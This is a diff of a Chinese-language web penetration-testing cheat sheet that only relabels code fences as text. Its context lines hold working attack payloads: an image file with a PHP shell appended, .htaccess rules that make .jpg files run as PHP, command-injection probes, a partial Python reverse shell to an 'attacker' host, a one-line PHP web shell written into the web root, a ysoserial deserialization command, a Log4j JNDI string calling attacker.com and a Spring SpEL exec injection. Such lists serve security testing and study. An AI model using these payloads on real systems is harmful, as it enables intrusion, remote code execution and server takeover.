@@ -28,7 +28,7 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### 3. .htaccess利用
 
-```
+```text
 # 上传.htaccess
 AddType application/x-httpd-php .jpg
 <FilesMatch "jpg">
@@ -44,7 +44,7 @@ SetHandler application/x-httpd-php
 
 ### 1. 基础测试
 
-```
+```text
 ; whoami
 | id
 & whoami
@@ -65,7 +65,7 @@ python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker",4
 
 ### 3. 写入WebShell
 
-```
+```text
 ; echo '<?php system($_GET["cmd"]);?>' > /var/www/html/shell.php
 ```
 
@@ -75,7 +75,7 @@ python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker",4
 
 ### PHP反序列化
 
-```
+```text
 # 生成Payload
 php -r 'echo serialize(new User("admin","cmd"));'
 
@@ -85,7 +85,7 @@ php -r 'echo serialize(new User("admin","cmd"));'
 
 ### Java反序列化
 
-```
+```text
 # 使用ysoserial
 java -jar ysoserial.jar CommonsCollections1 "command" > payload.ser
 ```
@@ -96,13 +96,13 @@ java -jar ysoserial.jar CommonsCollections1 "command" > payload.ser
 
 ### Log4j
 
-```
+```text
 ${jndi:ldap://attacker.com/Exploit}
 ```
 
 ### Spring SpEL
 
-```
+```text
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 ```
 
